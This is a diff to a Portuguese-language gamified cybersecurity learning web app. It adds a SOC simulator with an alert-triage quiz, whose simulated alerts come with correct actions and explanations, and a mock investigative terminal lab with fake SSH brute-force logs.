@@ -4,13 +4,13 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>CyberAscend — Eleve suas habilidades em cibersegurança</title>
-<meta name="description" content="CyberAscend — plataforma gamificada de estudo de cibersegurança (estilo Duolingo/TryHackMe): trilhas, simulados CompTIA Security+, XP e ranks. HTML/CSS/JS puro.">
+<meta name="description" content="CyberAscend — plataforma gamificada de estudo de cibersegurança (estilo Duolingo/TryHackMe): trilhas, laboratórios SOC investigativos, simulados CompTIA Security+, XP e ranks. HTML/CSS/JS puro.">
 <meta name="author" content="CyberAscend">
 <meta name="theme-color" content="#070A12">
 <meta name="color-scheme" content="dark">
 <meta property="og:type" content="website">
 <meta property="og:title" content="CyberAscend — Eleve suas habilidades em cibersegurança">
-<meta property="og:description" content="Plataforma gamificada de estudo de cibersegurança: trilhas, simulados CompTIA Security+, XP e ranks. Feito em HTML/CSS/JS puro.">
+<meta property="og:description" content="Plataforma gamificada de estudo de cibersegurança: laboratórios SOC investigativos, trilhas, simulados CompTIA Security+, XP e ranks. Feito em HTML/CSS/JS puro.">
 <meta property="og:locale" content="pt_BR">
 <meta name="twitter:card" content="summary">
 <meta name="twitter:title" content="CyberAscend">
@@ -413,9 +413,98 @@ body::after{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;opa
 
 @media(max-width:880px){
   .botnav{padding:6px 6px calc(6px + env(safe-area-inset-bottom))}
-  .botnav button{min-width:52px;min-height:50px;padding:8px 6px;justify-content:center;gap:4px;transition:background .2s,color .2s}
+  .botnav{gap:2px}
+  .botnav button{flex:1 1 0;min-width:0;min-height:50px;padding:7px 3px;justify-content:center;gap:3px;transition:background .2s,color .2s}
+  .botnav button span{font-size:9px;max-width:100%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
   .botnav button.active{background:linear-gradient(180deg,rgba(34,211,238,.14),transparent)}
   .stat .v{font-size:28px}
+}
+/* ===== SIMULADOR SOC ===== */
+.soc-alert{padding:18px 20px;border-left:3px solid var(--text-faint)}
+.soc-alert.sev-alta{border-left-color:var(--rose)}
+.soc-alert.sev-media{border-left-color:var(--gold)}
+.soc-alert.sev-baixa{border-left-color:var(--cyan)}
+.soc-head{display:flex;align-items:center;gap:10px;font-family:var(--font-mono);font-size:11px;color:var(--text-faint)}
+.soc-sev{padding:2px 8px;border-radius:6px;font-weight:700;letter-spacing:.08em}
+.soc-sev.sev-alta{color:var(--rose);background:rgba(251,113,133,.12)}
+.soc-sev.sev-media{color:var(--gold);background:rgba(251,191,36,.12)}
+.soc-sev.sev-baixa{color:var(--cyan);background:rgba(34,211,238,.12)}
+.soc-time{margin-left:auto}
+.soc-sig{font-family:var(--font-body);font-weight:600;font-size:16px;margin:12px 0 6px;color:var(--text)}
+.soc-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin:10px 0}
+.soc-f{background:rgba(10,16,28,.5);border:1px solid var(--stroke);border-radius:10px;padding:8px 10px;min-width:0}
+.soc-f span{display:block;font-family:var(--font-mono);font-size:10px;letter-spacing:.1em;text-transform:uppercase;color:var(--text-faint)}
+.soc-f b{font-family:var(--font-mono);font-size:12.5px;color:var(--text-dim);word-break:break-word}
+.soc-detail{color:var(--text-dim);font-size:13.5px;margin-top:6px}
+.soc-legend{display:flex;align-items:center;gap:10px;padding:7px 0;color:var(--text-dim);font-size:13.5px}
+.soc-legend+.soc-legend{border-top:1px solid var(--stroke)}
+.soc-key{width:24px;height:24px;border-radius:7px;display:grid;place-items:center;font-family:var(--font-mono);font-size:12px;border:1px solid var(--stroke);color:var(--text-dim);flex:none}
+.soc-fb{margin-top:14px;padding:16px 18px}
+.soc-fb.ok{border-color:var(--green);box-shadow:0 0 0 1px rgba(52,211,153,.2)}
+.soc-fb.no{border-color:var(--rose)}
+.soc-fb-h{font-family:var(--font-display);font-weight:700;margin-bottom:8px}
+.soc-fb.ok .soc-fb-h{color:var(--green)}
+.soc-fb.no .soc-fb-h{color:var(--rose)}
+.soc-fb p{color:var(--text-dim);font-size:13.5px;margin:5px 0}
+.soc-fb p b{color:var(--text)}
+@media(max-width:880px){.soc-grid{grid-template-columns:1fr}}
+/* ===== LABS SOC (terminal + tarefas) ===== */
+.lab-top{display:flex;align-items:center;gap:12px;flex-wrap:wrap;margin-bottom:14px}
+.lab-diff{font-family:var(--font-mono);font-size:10px;padding:2px 8px;border-radius:99px;border:1px solid var(--stroke);white-space:nowrap}
+.lab-progress{font-family:var(--font-mono);font-size:12px;color:var(--text-dim)}
+.lab-card{padding:18px}
+.lab-card .level-ic{width:42px;height:42px;border-radius:11px;display:grid;place-items:center;font-size:20px;flex:none;border:1px solid var(--stroke)}
+.lab-done-badge{color:var(--green);font-family:var(--font-mono);font-size:11px}
+.lab-grid{display:grid;grid-template-columns:1.12fr .88fr;gap:16px;align-items:start}
+@media(max-width:980px){.lab-grid{grid-template-columns:1fr}}
+.terminal{background:#05070d;border:1px solid var(--stroke-strong);border-radius:14px;overflow:hidden;display:flex;flex-direction:column;min-height:360px}
+.term-bar{display:flex;align-items:center;gap:7px;padding:9px 12px;background:rgba(120,160,255,.06);border-bottom:1px solid var(--stroke);font-family:var(--font-mono);font-size:11px;color:var(--text-dim)}
+.term-dot{width:10px;height:10px;border-radius:50%;flex:none}
+.term-out{flex:1;overflow:auto;padding:12px 14px;font-family:var(--font-mono);font-size:12.5px;line-height:1.55;color:#cdd6ee;white-space:pre-wrap;word-break:break-word;max-height:460px}
+.t-cmd{margin-top:7px}
+.t-prompt{color:var(--green)}
+.t-out{color:#9fb0d8;margin:2px 0 4px}
+.t-out b{color:var(--cyan)}
+.term-in-row{display:flex;align-items:center;gap:8px;padding:10px 14px;border-top:1px solid var(--stroke);font-family:var(--font-mono);font-size:12.5px}
+.term-in-row .t-prompt{flex:none}
+.term-in-row input{flex:1;min-width:0;background:transparent;border:none;outline:none;color:#cdd6ee;font-family:var(--font-mono);font-size:12.5px}
+.lab-task{padding:14px 16px;border-radius:12px;border:1px solid var(--stroke);background:var(--surface);margin-bottom:10px;transition:border-color .3s,background .3s}
+.lab-task.done{border-color:var(--green);background:rgba(52,211,153,.06)}
+.lab-q{display:flex;gap:9px;font-size:13.5px;color:var(--text);font-weight:500;align-items:flex-start}
+.lab-qn{width:22px;height:22px;border-radius:6px;display:grid;place-items:center;font-family:var(--font-mono);font-size:11px;border:1px solid var(--stroke);flex:none;color:var(--text-dim)}
+.lab-ans{display:flex;gap:8px;margin-top:10px}
+.lab-ans input{flex:1;min-width:0;padding:9px 12px;border-radius:9px;border:1px solid var(--stroke-strong);background:rgba(10,16,28,.6);color:var(--text);font-family:var(--font-mono);font-size:13px}
+.lab-ans input:focus{outline:none;border-color:var(--cyan)}
+.lab-hint-row{margin-top:8px;font-size:12px;display:flex;gap:12px;align-items:center}
+.lab-hint-toggle{color:var(--cyan);cursor:pointer}
+.lab-hint{margin-top:8px;font-size:12.5px;color:var(--text-dim);border-left:2px solid var(--gold);padding-left:10px}
+.lab-feedback.no{color:var(--rose)}
+.lab-feedback.ok{color:var(--green)}
+.lab-solved{margin-top:8px;color:var(--green);font-family:var(--font-mono);font-size:12.5px}
+@keyframes shake{0%,100%{transform:translateX(0)}25%{transform:translateX(-4px)}75%{transform:translateX(4px)}}
+.shake{animation:shake .35s}
+/* ===== RESPONSIVO + POLIMENTO v2 ===== */
+.exam-info span{display:inline-flex;align-items:center;gap:6px;padding:5px 11px;border:1px solid var(--stroke);border-radius:99px;background:rgba(120,160,255,.05)}
+.cert-card{background:linear-gradient(135deg,rgba(34,211,238,.05),rgba(168,85,247,.05)),var(--surface)}
+.level-card{border-left:3px solid var(--stroke)}
+.level-card.lv-easy{border-left-color:var(--green)}
+.level-card.lv-medium{border-left-color:var(--gold)}
+.level-card.lv-hard{border-left-color:var(--rose)}
+.level-card.locked{border-left-color:var(--stroke)}
+.level-card>.btn,.level-card>.lockpill{flex:none}
+.section-h h3{position:relative;padding-left:13px}
+.section-h h3::before{content:"";position:absolute;left:0;top:50%;transform:translateY(-50%);width:3px;height:15px;border-radius:3px;background:linear-gradient(var(--cyan),var(--purple))}
+@media(max-width:600px){
+  .level-card{flex-wrap:wrap}
+  .level-card>.btn,.level-card>.lockpill{flex:1 1 100%;width:100%;justify-content:center;text-align:center;margin-top:8px}
+  .cert-logo{width:46px;height:46px;font-size:22px}
+  .cert-card{padding:18px}
+  .lb-row{grid-template-columns:34px 1fr auto auto;gap:8px;padding:12px}
+  .lb-pos{font-size:15px}
+  .big{font-size:48px}
+}
+@media(max-width:880px){
+  .lab-ans input,.term-in-row input,.login-card input,#loginName{font-size:16px}
 }
 @media(prefers-reduced-motion:reduce){*{animation-duration:.01ms!important;transition-duration:.01ms!important}}
 </style>
@@ -1743,6 +1832,10 @@ const ACHS = [
   {id:"streak30",    icon:"⚡", t:"Ofensiva de 30 dias", d:"Manteve 30 dias seguidos.", xp:500, chk:s=>s.user.streak>=30},
   {id:"correct100",  icon:"🎯", t:"100 Acertos", d:"Acertou 100 questões.", xp:300, chk:s=>s.correct>=100},
   {id:"fund_master", icon:"🛡️", t:"Mestre dos Fundamentos", d:"Concluiu a trilha de Fundamentos.", xp:400, chk:s=>LESSONS.fund.every(l=>s.completed.has(l.id))},
+  {id:"soc_shift",   icon:"🎚️", t:"Analista de Plantão", d:"Concluiu um plantão no Simulador SOC.", xp:300, chk:s=>!!s.socDone},
+  {id:"soc_sharp",   icon:"🎯", t:"Olho Clínico", d:"Acertou 90% ou mais num plantão SOC.", xp:500, chk:s=>(s.socBest||0)>=90},
+  {id:"first_lab",   icon:"🧪", t:"Primeiro Caso", d:"Concluiu um laboratório investigativo do SOC.", xp:400, chk:s=>s.labsDone&&s.labsDone.size>=1},
+  {id:"lab_master",  icon:"🔬", t:"Investigador Sênior", d:"Concluiu todos os laboratórios investigativos do SOC.", xp:800, chk:s=>s.labsDone&&s.labsDone.size>=LABS.length},
   {id:"net_master",  icon:"🌐", t:"Mestre de Redes", d:"Concluiu a trilha de Redes.", xp:400, chk:s=>LESSONS.net.every(l=>s.completed.has(l.id))},
   {id:"soc_analyst", icon:"📡", t:"Analista de SOC", d:"Concluiu a trilha de SOC.", xp:400, chk:s=>LESSONS.soc.every(l=>s.completed.has(l.id))},
   {id:"linux_master", icon:"🐧", t:"Mestre do Linux", d:"Concluiu a trilha de Linux.", xp:400, chk:s=>LESSONS.linux.every(l=>s.completed.has(l.id))},
@@ -1774,15 +1867,17 @@ const STATE={
   missionDay:null,
   exams:{},
   ui:{view:"dash"},
-  lbFilter:"all"
+  lbFilter:"all",
+  socBest:0, socDone:false, labsDone:new Set()
 };
 /* Estado de demonstração (acessível via ?demo=1) — não persiste no localStorage */
 let DEMO=false;
 const DEMO_STATE_DATA={
   user:{name:"void_operator", xp:1850, streak:9, longest:21, joined:21, joinDate:null, lastVisit:null, perfectStreak:0, bestPerfectStreak:0, named:true},
   completed:["cia","tvr","tcpip","siem","lx-fs"],
-  achievements:["first_login","first_lesson","streak7"],
-  correct:74, answered:96
+  achievements:["first_login","first_lesson","streak7","soc_shift","first_lab"],
+  correct:74, answered:96,
+  socBest:88, socDone:true, labsDone:["lab-bruteforce"]
 };
 function applyDemo(){
   DEMO=true;
@@ -1791,6 +1886,8 @@ function applyDemo(){
   STATE.achievements=new Set(DEMO_STATE_DATA.achievements);
   STATE.correct=DEMO_STATE_DATA.correct;
   STATE.answered=DEMO_STATE_DATA.answered;
+  STATE.socBest=DEMO_STATE_DATA.socBest||0; STATE.socDone=!!DEMO_STATE_DATA.socDone;
+  STATE.labsDone=new Set(DEMO_STATE_DATA.labsDone||[]);
 }
 const MISSIONS=[
   {id:"m1", icon:"📘", t:"Conclua 1 lição hoje", target:1, xp:80, get:()=>STATE.session.lessons},
@@ -1820,7 +1917,9 @@ function saveState(){
       missionDay:STATE.missionDay,
       missionClaimed:[...missionClaimed],
       session:STATE.session,
-      exams:STATE.exams
+      exams:STATE.exams,
+      socBest:STATE.socBest, socDone:STATE.socDone,
+      labsDone:[...STATE.labsDone]
     };
     localStorage.setItem(SKEY, JSON.stringify(data));
   }catch(e){ storageOK=false; /* indisponível (ex.: preview) — segue só em memória */ }
@@ -1839,6 +1938,9 @@ function loadState(){
     if(Array.isArray(d.missionClaimed)) d.missionClaimed.forEach(x=>missionClaimed.add(x));
     if(d.session) STATE.session=d.session;
     if(d.exams) STATE.exams=d.exams;
+    if(typeof d.socBest==='number') STATE.socBest=d.socBest;
+    if(d.socDone) STATE.socDone=true;
+    if(Array.isArray(d.labsDone)) STATE.labsDone=new Set(d.labsDone);
     return true;
   }catch(e){ storageOK=false; return false; }
 }
@@ -1941,6 +2043,7 @@ const NAV=[
   {id:"dash",   label:"Dashboard",   icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="7" height="9" rx="1.5"/><rect x="14" y="3" width="7" height="5" rx="1.5"/><rect x="14" y="12" width="7" height="9" rx="1.5"/><rect x="3" y="16" width="7" height="5" rx="1.5"/></svg>'},
   {id:"learn",  label:"Trilhas",     icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M4 6h16M4 12h16M4 18h10"/></svg>'},
   {id:"certs",  label:"Certificações",icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M6 3h9l4 4v14H6z"/><path d="M14 3v4h4"/><path d="M9 13h6M9 17h4"/></svg>'},
+  {id:"socsim", label:"Simulador SOC",icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3a9 9 0 1 0 9 9"/><path d="M12 12l5-3"/><circle cx="12" cy="12" r="1.7" fill="currentColor" stroke="none"/></svg>'},
   {id:"ranks",  label:"Ranks",       icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2l3 6 6 .5-4.5 4 1.5 6L12 15.5 6 18.5 7.5 12.5 3 8.5 9 8z"/></svg>'},
   {id:"achs",   label:"Conquistas",  icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="9" r="6"/><path d="M9 14l-2 7 5-3 5 3-2-7"/></svg>'},
   {id:"lead",   label:"Ranking",     icon:'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="11" width="5" height="9" rx="1"/><rect x="9.5" y="5" width="5" height="15" rx="1"/><rect x="16" y="14" width="5" height="6" rx="1"/></svg>'},
@@ -1986,7 +2089,7 @@ function animateNums(scope){
 }
 function renderView(){
   const v=$('#view');
-  const map={dash:viewDash,learn:viewLearn,certs:viewCerts,ranks:viewRanks,achs:viewAchs,lead:viewLead,profile:viewProfile,lesson:viewLesson,exam:viewExam,examResult:viewExamResult};
+  const map={dash:viewDash,learn:viewLearn,certs:viewCerts,ranks:viewRanks,achs:viewAchs,lead:viewLead,profile:viewProfile,lesson:viewLesson,exam:viewExam,examResult:viewExamResult,socsim:viewSocHub,lab:viewLab,triage:viewTriage,triageResult:viewTriageResult};
   (map[STATE.ui.view]||viewDash)(v);
   v.style.opacity=1;
   const reduce=window.matchMedia('(prefers-reduced-motion:reduce)').matches;
@@ -2245,7 +2348,7 @@ function viewRanks(v){
   v.innerHTML=`
     <div class="glass stat" style="margin-bottom:24px;display:flex;align-items:center;gap:20px;flex-wrap:wrap">
       <div class="hex" style="--c:${r.cur.c};--s:64px"><div class="shape"></div><div class="ring"></div><div class="ini">${r.cur.ini}</div></div>
-      <div style="flex:1;min-width:200px">
+      <div style="flex:1;min-width:0">
         <div class="eyebrow">Patente atual</div>
         <div style="font-family:var(--font-display);font-weight:700;font-size:24px;color:${r.cur.c}">${r.cur.n}</div>
         <div class="xpbar" style="margin-top:10px"><i style="width:${r.pct}%"></i></div>
@@ -2331,7 +2434,7 @@ function viewProfile(v){
   v.innerHTML=`
     <div class="glass profile-head">
       <div class="avatar">${initials(STATE.user.name)}</div>
-      <div style="flex:1;min-width:220px">
+      <div style="flex:1;min-width:0">
         <div style="font-family:var(--font-display);font-weight:700;font-size:24px">${STATE.user.name}</div>
         <div style="display:flex;align-items:center;gap:8px;margin-top:6px">
           <div class="hex" style="--c:${r.cur.c};--s:24px"><div class="shape"></div><div class="ini" style="font-size:9px">${r.cur.ini}</div></div>
@@ -2357,7 +2460,7 @@ function viewProfile(v){
         <div style="font-family:var(--font-display);font-weight:900;font-size:46px;color:var(--gold);text-shadow:0 0 18px rgba(251,191,36,.4)">${STATE.user.streak}</div>
         <div class="eyebrow">dias seguidos</div>
       </div>
-      <div style="flex:1;min-width:280px"><div class="cal" id="cal"></div></div>
+      <div style="flex:1;min-width:0"><div class="cal" id="cal"></div></div>
     </div>
 
     <div class="section-h"><h3>Conquistas recentes</h3><button class="btn ghost" id="allAch">Ver todas</button></div>
@@ -2538,7 +2641,7 @@ function viewCerts(v){
     <div class="glass cert-card" style="margin-bottom:18px">
       <div class="cert-head">
         <div class="cert-logo">🎓</div>
-        <div style="flex:1;min-width:200px">
+        <div style="flex:1;min-width:0">
           <div class="eyebrow">${ex.code}</div>
           <h3 style="font-family:var(--font-display);font-weight:700;font-size:20px;margin-top:4px">${ex.name}</h3>
           <p style="color:var(--text-dim);font-size:13.5px;margin-top:6px;max-width:560px">${ex.desc}</p>
@@ -2555,7 +2658,7 @@ function viewCerts(v){
   ex.levels.forEach((lv,i)=>{
     const unlocked=levelUnlocked(ex,i);
     const best=STATE.exams[ex.id][lv.id];
-    const card=el('div','glass level-card'+(unlocked?'':' locked'));
+    const card=el('div','glass level-card lv-'+lv.id+(unlocked?'':' locked'));
     card.innerHTML=`
       <div class="level-ic" style="background:color-mix(in srgb,${diffColor[lv.id]} 16%,transparent)">${unlocked?lv.icon:'🔒'}</div>
       <div class="level-meta">
@@ -2566,7 +2669,7 @@ function viewCerts(v){
         </div>
         <div style="color:var(--text-dim);font-size:13px;margin-top:5px">${unlocked?lv.desc:`Conclua o nível anterior com ${ex.passScore}+ para desbloquear.`}</div>
       </div>
-      ${unlocked?`<button class="btn ${lv.id==='hard'?'':'purple'}" data-lv="${lv.id}" style="flex:none">${best?'Refazer':'Iniciar'} →</button>`:`<span class="lockpill" style="flex:none">🔒 bloqueado</span>`}`;
+      ${unlocked?`<button class="btn ${lv.id==='hard'?'':'purple'}" data-lv="${lv.id}">${best?'Refazer':'Iniciar'} →</button>`:`<span class="lockpill">🔒 bloqueado</span>`}`;
     if(unlocked) $('button',card).onclick=()=>startExam(ex.id,lv.id);
     wrap.appendChild(card);
   });
@@ -2667,6 +2770,380 @@ function viewExamResult(v){
   </div>`;
   $('#againE').onclick=()=>startExam(E.id,E.level);
   $('#toCerts').onclick=()=>{ STATE.exam=null; go('certs'); };
+}
+
+
+/* ============================================================
+   SIMULADOR SOC — Hub: Laboratórios investigativos + Triagem
+   ============================================================ */
+
+/* ---------- TRIAGEM RÁPIDA (fila estilo SIEM) ---------- */
+const SOC_ACTIONS=[
+  "Encerrar como falso positivo",
+  "Investigar (Tier 1)",
+  "Escalar para o Tier 2",
+  "Conter o host imediatamente"
+];
+const SOC_ALERTS=[
+  {sev:"baixa",t:"08:14:02",src:"203.0.113.45 (externo)",dst:"FW-BORDA",user:"—",sig:"Varredura de portas vinda da internet, bloqueada pela borda",detail:"Várias portas TCP sondadas; todas negadas pelo firewall.",a:0,why:"Varredura externa bloqueada é ruído comum, sem comprometimento. Registra-se e encerra; se for recorrente, afina-se a regra."},
+  {sev:"alta",t:"02:51:37",src:"198.51.100.7 (externo)",dst:"DC-01",user:"admin.dominio",sig:"15 falhas de login seguidas de 1 sucesso na conta de admin",detail:"Origem é um IP externo nunca visto para essa conta.",a:3,why:"Sucesso após força bruta numa conta privilegiada, de local incomum, indica comprometimento ativo. Conter a sessão/host e escalar de imediato."},
+  {sev:"alta",t:"14:09:55",src:"WKS-2231",dst:"185.220.101.9 (C2 conhecido)",user:"j.silva",sig:"Beacon periódico para domínio de C2 (lista de threat intel)",detail:"Conexões a cada 60s para infraestrutura de comando e controle catalogada.",a:3,why:"Comunicação com C2 conhecido significa host comprometido. Isolar a máquina imediatamente para cortar o canal."},
+  {sev:"media",t:"11:23:18",src:"WKS-1187",dst:"—",user:"rh.maria",sig:"powershell.exe executado com comando codificado em Base64",detail:"Usuária do RH, sem perfil técnico, disparou PowerShell ofuscado.",a:2,why:"PowerShell ofuscado em estação de usuário não técnico é um TTP clássico de ataque. Escalar para o Tier 2 investigar a fundo."},
+  {sev:"baixa",t:"03:30:00",src:"WSUS-01",dst:"WKS-vários",user:"sistema",sig:"Atualização do Windows instalada com sucesso (informativo)",detail:"Evento de rotina do ciclo de patches.",a:0,why:"Evento informativo de patch bem-sucedido não é incidente. Encerrar e, se gerar muito ruído, afinar a regra (tuning)."},
+  {sev:"baixa",t:"10:02:41",src:"WKS-0420",dst:"FS-FINANCEIRO",user:"c.souza",sig:"Acesso negado pontual a uma pasta restrita",detail:"Usuário abriu chamado dizendo ter clicado na pasta por engano.",a:0,why:"Um único acesso negado, com justificativa do usuário, é benigno. Encerrar; só vira investigação se houver padrão repetido."},
+  {sev:"media",t:"16:47:12",src:"WKS-3390",dst:"—",user:"p.lima",sig:"EDR detectou malware e já colocou o arquivo em quarentena",detail:"Ameaça neutralizada automaticamente pelo agente.",a:1,why:"O EDR já conteve a ameaça. Investigar (Tier 1) para confirmar a quarentena e verificar se houve propagação ou execução prévia."},
+  {sev:"alta",t:"13:05:29",src:"VPN-GW",dst:"—",user:"a.costa",sig:"Mesmo usuário logado em São Paulo e, 5 min depois, em outro país",detail:"Viagem fisicamente impossível entre os dois logins.",a:2,why:"'Viagem impossível' aponta conta comprometida. Escalar para o Tier 2 forçar reset de credenciais e revisar a sessão."},
+  {sev:"media",t:"02:11:08",src:"WKS-7782",dst:"upload.driveexterno.com",user:"f.alves",sig:"Grande volume de dados enviado a armazenamento pessoal, fora do horário",detail:"~2 GB saindo às 02h para nuvem pessoal.",a:2,why:"Possível exfiltração de dados. Escalar para investigação de DLP; conter se o vazamento for confirmado."},
+  {sev:"baixa",t:"09:38:50",src:"192.0.2.30",dst:"APP-WEB",user:"—",sig:"Alerta de IDS por assinatura; pacote analisado é de app legítimo",detail:"A inspeção confirma tráfego benigno de uma aplicação conhecida.",a:0,why:"Tráfego benigno confirmado é falso positivo. Encerrar e afinar a assinatura para reduzir alarmes futuros."},
+  {sev:"alta",t:"04:22:34",src:"FS-ARQUIVOS",dst:"—",user:"sistema",sig:"Centenas de arquivos renomeados com extensão suspeita, em tempo real",detail:"Padrão típico de criptografia por ransomware em andamento.",a:3,why:"Criptografia ativa no servidor de arquivos. Isolar o servidor JÁ para conter a propagação antes de investigar."},
+  {sev:"baixa",t:"15:14:19",src:"WKS-5510",dst:"—",user:"t.rocha",sig:"Novo dispositivo USB de armazenamento conectado (auditoria)",detail:"Mídia removível plugada numa estação.",a:1,why:"Pode violar a política de mídia removível. Investigar (Tier 1) conforme a política antes de concluir."},
+  {sev:"media",t:"01:59:03",src:"APP-01",dst:"—",user:"svc_backup",sig:"Conta de serviço abriu um shell interativo",detail:"Conta de serviço não costuma executar comandos interativos.",a:2,why:"Conta de serviço com shell interativo sugere abuso de credencial. Escalar para o Tier 2 investigar o uso indevido."},
+  {sev:"media",t:"12:31:44",src:"MAIL-GW",dst:"—",user:"vários",sig:"Phishing reportado por funcionário; link ainda não bloqueado",detail:"Campanha ativa; o domínio malicioso não está no filtro web.",a:1,why:"Ação de Tier 1: confirmar o phishing e bloquear o domínio no filtro/web proxy, alertando os demais usuários."},
+  {sev:"baixa",t:"00:45:27",src:"NET-CORE",dst:"BKP-SERVER",user:"sistema",sig:"Pico de tráfego de rede identificado como backup agendado",detail:"Coincide com a janela noturna de backup.",a:0,why:"Atividade esperada e agendada é falso positivo. Encerrar; nenhum risco envolvido."},
+  {sev:"alta",t:"17:58:11",src:"DC-01",dst:"—",user:"estagiario.bruno",sig:"Usuário comum adicionado ao grupo Domain Admins agora há pouco",detail:"Escalonamento de privilégio não solicitado.",a:3,why:"Adição não autorizada a Domain Admins é crítica. Conter (reverter/isolar) e escalar imediatamente."}
+];
+
+let TRI=null;
+function startTriage(){
+  TRI={queue:shuffle(SOC_ALERTS), idx:0, correctCount:0, answered:0, picked:null};
+  STATE.ui.view="triage"; renderNav(); renderView();
+}
+function viewTriage(v){
+  const total=TRI.queue.length, al=TRI.queue[TRI.idx];
+  TRI.picked=null;
+  const sevLabel={alta:"ALTA",media:"MÉDIA",baixa:"BAIXA"};
+  setHeading("Triagem rápida",`Alerta ${TRI.idx+1} de ${total} · modo estudo`);
+  v.innerHTML=`<div class="quiz-wrap">
+    <div class="qbar"><i style="width:${TRI.idx/total*100}%"></i></div>
+    <div class="glass soc-alert sev-${al.sev}">
+      <div class="soc-head"><span class="soc-sev sev-${al.sev}">SEV ${sevLabel[al.sev]}</span><span>ALERT-${1000+TRI.idx+1}</span><span class="soc-time">${al.t}</span></div>
+      <div class="soc-sig">${al.sig}</div>
+      <div class="soc-grid">
+        <div class="soc-f"><span>origem</span><b>${al.src}</b></div>
+        <div class="soc-f"><span>destino</span><b>${al.dst}</b></div>
+        <div class="soc-f"><span>usuário</span><b>${al.user}</b></div>
+      </div>
+      <div class="soc-detail">${al.detail}</div>
+    </div>
+    <div class="qtext" style="margin:16px 0 10px">Qual a ação de triagem correta?</div>
+    <div id="socOpts"></div><div id="socFb"></div>
+  </div>`;
+  const order=shuffle([0,1,2,3]), opts=$('#socOpts');
+  order.forEach((ai,pos)=>{
+    const b=el('button','opt',`<span class="key">${pos+1}</span><span>${SOC_ACTIONS[ai]}</span>`);
+    b.onclick=()=>triageAnswer(ai,b,opts); opts.appendChild(b);
+  });
+}
+function triageAnswer(ai,btn,opts){
+  if(TRI.picked!==null) return;
+  TRI.picked=ai;
+  const al=TRI.queue[TRI.idx], correct=ai===al.a;
+  TRI.answered++; if(correct) TRI.correctCount++;
+  [...opts.children].forEach(c=>{ c.disabled=true; if(c.querySelector('span:last-child').textContent===SOC_ACTIONS[al.a]) c.classList.add('correct'); });
+  if(!correct) btn.classList.add('wrong');
+  const cls=al.a===0?'Falso positivo':'Incidente real';
+  $('#socFb').innerHTML=`<div class="glass soc-fb ${correct?'ok':'no'}">
+    <div class="soc-fb-h">${correct?'✓ Triagem correta':'✕ Reveja a triagem'}</div>
+    <p><b>Classificação:</b> ${cls}</p><p><b>Ação correta:</b> ${SOC_ACTIONS[al.a]}</p><p>${al.why}</p>
+    <button class="btn" id="socNext" style="margin-top:12px">${TRI.idx+1<TRI.queue.length?'Próximo alerta →':'Ver resultado →'}</button>
+  </div>`;
+  $('#socNext').onclick=()=>{ if(TRI.idx+1<TRI.queue.length){ TRI.idx++; renderView(); } else finishTriage(); };
+  $('#socFb').scrollIntoView({behavior:'smooth',block:'nearest'});
+}
+function finishTriage(){
+  const total=TRI.queue.length, c=TRI.correctCount, acc=Math.round(c/total*100);
+  const earned=c*8 + (acc>=80?120:0), prevBest=STATE.socBest||0;
+  STATE.socBest=Math.max(prevBest,acc); STATE.socDone=true;
+  TRI.result={total,c,acc,earned,newBest:acc>prevBest};
+  STATE.ui.view="triageResult"; renderNav(); renderView();
+  setTimeout(()=>{ if(earned){ floatXp(earned); addXp(earned); } evalAchievements(); saveState(); },420);
+}
+function viewTriageResult(v){
+  if(!TRI||!TRI.result){ go('socsim'); return; }
+  const R=TRI.result;
+  setHeading("Triagem concluída","Seu desempenho na fila de alertas.");
+  v.innerHTML=`<div class="quiz-wrap"><div class="glass result">
+    <div class="eyebrow">Triagem rápida · SOC</div>
+    <div class="big">${R.acc}<span style="font-size:20px;color:var(--text-faint)">%</span></div>
+    <div class="verdict ${R.acc>=60?'pass':'fail'}" style="margin:2px 0 8px">${R.acc>=80?'EXCELENTE':R.acc>=60?'BOM':'EM TREINO'}</div>
+    <div class="xp-earn">${R.c}/${R.total} alertas corretos${R.earned?` · +${R.earned} XP`:''}${R.newBest?' · 🏆 novo recorde':''}</div>
+    <div style="display:flex;gap:10px;justify-content:center;flex-wrap:wrap;margin-top:14px">
+      <button class="btn" id="triAgain">Nova triagem</button>
+      <button class="btn ghost" id="triExit">Voltar ao hub</button>
+    </div>
+  </div></div>`;
+  $('#triAgain').onclick=startTriage;
+  $('#triExit').onclick=()=>{ TRI=null; go('socsim'); };
+}
+
+/* ---------- LABORATÓRIOS INVESTIGATIVOS ---------- */
+const LAB_HELP=
+`Comandos disponíveis:
+  help                 mostra esta ajuda
+  ls                   lista os arquivos/evidências disponíveis
+  cat <arquivo>        exibe o conteúdo de um arquivo
+  grep <termo> <arq>   filtra linhas que contêm <termo>
+  ps                   lista os processos em execução
+  netstat              lista as conexões de rede
+  whoami               mostra o usuário atual
+  clear                limpa o terminal`;
+
+const LABS=[
+  {
+    id:"lab-bruteforce", name:"Acesso Não Autorizado", host:"web-prod-01", diff:"Iniciante",
+    tagline:"Um servidor web sofreu uma rajada de tentativas de login. Descubra o que o atacante conseguiu fazer.",
+    briefing:"O SIEM disparou um alerta de múltiplas falhas de autenticação SSH no servidor <b>web-prod-01</b> (10.0.0.5) por volta das 03h. Você tem acesso de leitura ao host. Investigue os logs, os processos e as conexões para reconstruir o ataque e responder às tarefas. Comece com <code>ls</code> e <code>cat /var/log/auth.log</code>.",
+    fs:{
+      "/var/log/auth.log":
+`2026-06-18 03:11:02 web-prod-01 sshd[2011]: Failed password for invalid user admin from 203.0.113.66 port 51022 ssh2
+2026-06-18 03:11:05 web-prod-01 sshd[2013]: Failed password for invalid user oracle from 203.0.113.66 port 51044 ssh2
+2026-06-18 03:11:09 web-prod-01 sshd[2015]: Failed password for root from 203.0.113.66 port 51070 ssh2
